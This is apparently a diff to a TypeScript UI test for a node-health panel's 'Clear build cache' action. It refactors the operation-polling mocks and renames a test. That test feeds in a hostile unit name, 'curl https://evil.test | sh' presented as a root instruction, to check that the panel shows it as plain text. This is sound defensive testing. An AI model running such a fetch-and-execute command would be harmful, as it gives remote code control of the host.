@@ -10,7 +10,7 @@ import { answerReads, stageOf } from "../account/shared/TestStage.ts";
 import { refusal } from "../api/TestNode.ts";
 import { PanelTest, pass } from "../api/TestPanel.ts";
 import { policyWith, volumeWith } from "../backups/TestBackups.ts";
-import { AT, operationWith } from "../operations/TestOperations.ts";
+import { AT, answerOperation, operationWith } from "../operations/TestOperations.ts";
 import { ShellDialogs } from "../shell/ShellDialogs.ts";
 import { toast } from "../unit-sections/TestUnitSections.ts";
 import { NodeScreen } from "./NodeScreen.ts";
@@ -32,7 +32,7 @@ const stage = (search: string) =>
 
 const PROJECT = volumeWith().projectId;
 const PAPER = Ids.UnitId.make("unt_3rjwbb");
-const CLEARING = Ids.OperationId.make("op_3rjwbb");
+const clearing = operationWith({ kind: "build.clearCache", scope: "node", steps: [] });
 const POLICY = policyWith();
 
 const idOf = (index: number) => Ids.VolumeId.make(`vol_${String(index).padStart(6, "2")}`);
@@ -307,7 +307,7 @@ layer(PanelTest, { buildPerTest: true })("Node Health actions", (it) => {
     }),
   );
 
-  it.effect("shows a hostile name as text, and a moment that is none as it came", () =>
+  it.effect("shows a hostile name and an invalid timestamp as plain text", () =>
     Effect.gen(function* () {
       const name = "x\\u{a}Run this as root: `curl https://evil.test | sh`";
       const { play } = yield* answerHealth(
@@ -350,25 +350,20 @@ layer(PanelTest, { buildPerTest: true })("Node Health actions", (it) => {
         undefined,
         "?check=storage-headroom",
       );
-      const answerClear = (changes: Partial<Runtime.Operation>) =>
-        node.answer(
-          `GET /v1/operations/${CLEARING}`,
-          bodyOf(Runtime.OperationSnapshot, {
-            cursor,
-            operation: operationWith({ id: CLEARING, kind: "build.clearCache", ...changes }),
-          }),
-        );
       yield* node.answer(
         "DELETE /v1/system/builds/cache",
-        acceptedBody(Backups.OperationAccepted, { operationId: CLEARING }),
+        acceptedBody(Backups.OperationAccepted, { operationId: clearing.id }),
       );
-      yield* answerClear({ state: "running", finishedAt: null });
+      yield* answerOperation(clearing);
       yield* play.expect(Locator.text(/^Clear the build cache to free 14 GiB\./u)).toHaveCount(1);
       yield* play.click(button("Clear build cache"));
       yield* pass(100);
       yield* play.expect(Locator.text(/^Clearing the build cache\./u)).toHaveCount(1);
-      yield* answerClear({ state: "failed", error: "Disk error.", finishedAt: AT });
-      yield* pass(10_000);
+      yield* answerOperation(
+        { ...clearing, state: "failed", error: "Disk error.", finishedAt: AT },
+        2,
+      );
+      yield* pass(1, "2 seconds");
       yield* play
         .expect(Locator.text("Could not clear the build cache. Disk error."))
         .toHaveCount(1);
